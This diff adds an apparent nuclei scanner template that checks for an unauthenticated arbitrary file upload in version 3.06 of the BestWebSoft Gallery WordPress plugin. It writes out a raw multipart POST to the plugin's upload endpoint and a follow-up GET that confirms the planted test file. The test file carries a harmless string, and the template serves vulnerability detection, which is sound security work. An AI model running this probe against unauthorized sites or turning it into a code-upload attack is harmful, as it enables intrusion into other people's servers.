@@ -1,0 +1,57 @@
+id: wp-gallery-file-upload
+name: WordPress Plugin Gallery 3.06 - Arbitrary File Upload
+author: r3Y3r53
+severity: high
+description: The Gallery by BestWebSoft WordPress plugin was affected by an Unauthenticated File Upload PHP Code Execution security vulnerability.
+tags:
+- wp
+- wp-plugin
+- wordpress
+- wpscan
+- file-upload
+- intrusive
+- vuln
+- nuclei
+references:
+- https://www.exploit-db.com/exploits/18998
+- http://wordpress.org/extend/plugins/gallery-plugin/
+- http://downloads.wordpress.org/plugin/gallery-plugin.3.06.zip
+- https://wpscan.com/vulnerability/049c8518-1f52-4aa4-b0b3-218289727353
+info:
+  remediation: Fixed in version 3.1.1
+  imported-from: nuclei
+variables:
+  filename: vpmcu
+  randstr: j9GNUzJ5NQGCd4Lc
+requests:
+- raw:
+  - 'POST /wp-content/plugins/gallery-plugin/upload/php.php HTTP/1.1
+
+    Host: {{Host}}
+
+    Content-Type: multipart/form-data; boundary=WebKitFormBoundary20kgW2hEKYaeF5iP
+
+
+    --WebKitFormBoundary20kgW2hEKYaeF5iP
+
+    Content-Disposition: form-data; name="qqfile"; filename="vpmcu.png"
+
+
+    j9GNUzJ5NQGCd4Lc
+
+
+    --WebKitFormBoundary20kgW2hEKYaeF5iP--'
+  - 'GET /wp-content/plugins/gallery-plugin/upload/files/vpmcu.png HTTP/1.1
+
+    Host: {{Host}}
+
+
+    '
+  redirects: false
+  matchers-condition: or
+  matchers:
+  - type: dsl
+    condition: and
+    dsl:
+    - contains(content_type_1, "text/html") && contains(content_type_2, "image/png")
+    - contains(body_1, "success:true") && contains(body_2, "j9GNUzJ5NQGCd4Lc")
